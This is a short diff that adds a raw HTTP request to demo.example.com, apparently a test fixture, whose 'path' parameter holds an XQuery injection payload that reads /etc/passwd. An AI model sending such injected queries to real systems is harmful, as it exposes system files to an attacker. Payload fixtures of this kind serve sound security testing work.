@@ -1,0 +1,4 @@
+GET /a?path=for%20$u%20in%20doc(\u0027/etc/passwd\u0027)%20return%20$u HTTP/1.1
+Host: demo.example.com
+Connection: close
+
